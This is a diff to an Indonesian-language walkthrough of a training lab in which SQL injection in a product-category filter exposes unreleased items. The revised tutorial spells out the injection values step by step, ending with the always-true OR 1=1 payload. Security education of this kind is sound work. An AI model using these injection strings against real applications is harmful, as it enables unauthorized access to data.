@@ -123,18 +123,23 @@ Untuk menyelesaikan lab, lakukan serangan SQL injection yang menyebabkan aplikas
 
 ![Burp — sadap kategori request](images/lab-0.1-retrieving-hidden-data/intercept-01.png)
 
-![Repeater — tanda kutip tunggal menimbulkan error](images/lab-0.1-retrieving-hidden-data/error-01.png)
+![Repeater — tanda kutip tunggal `Lifestyle'` menimbulkan 500 error](images/lab-0.1-retrieving-hidden-data/01-error-single-quote.png)
 
-![Repeater — komentari sisa dengan --+](images/lab-0.1-retrieving-hidden-data/comment-01.png)
+![Repeater — komentari sisa dengan `Lifestyle'--` menghasilkan 200 OK](images/lab-0.1-retrieving-hidden-data/02-comment-out-rest.png)
 
-![Repeater — OR 1=1 mengembalikan semua produk](images/lab-0.1-retrieving-hidden-data/true-01.png)
+![Repeater — kondisi false `Lifestyle'+OR+1=0--` hanya mengembalikan produk Lifestyle](images/lab-0.1-retrieving-hidden-data/03-or-1-0-false-condition.png)
+
+![Repeater — kondisi true `Lifestyle'+OR+1=1--` mengembalikan semua produk](images/lab-0.1-retrieving-hidden-data/04-or-1-1-all-products.png)
+
+![Lab selesai — "Congratulations, you solved the lab!"](images/lab-0.1-retrieving-hidden-data/05-lab-solved.png)
 
 ##### Tutorial
 
-1. Sadap request kategori dan kirim ke **Repeater**.
-2. `category=Gifts'` → `500 Internal Server Error`.
-3. `category=Gifts'--` → `200 OK` (mengomentari sisa).
-4. `category=Gifts'+OR+1=1--` → menampilkan produk belum dirilis — **lab selesai**.
+1. Buka lab dan sadap request kategori (`GET /filter?category=Lifestyle`), lalu kirim ke **Repeater**.
+2. `category=Lifestyle'` → `500 Internal Server Error` (tanda kutip tunggal mematahkan kueri SQL).
+3. `category=Lifestyle'--` → `200 OK` (`--` mengomentari sisa kueri, termasuk `AND released = 1`).
+4. `category=Lifestyle'+OR+1=0--` → `200 OK` tetapi hanya produk `Lifestyle` yang dikembalikan (`1=0` false, jadi `OR` tidak menambah apa pun).
+5. `category=Lifestyle'+OR+1=1--` → `200 OK` dan mengembalikan **semua** produk, termasuk yang belum dirilis (`1=1` selalu true) — **lab selesai**.
 
 ##### Referensi
 
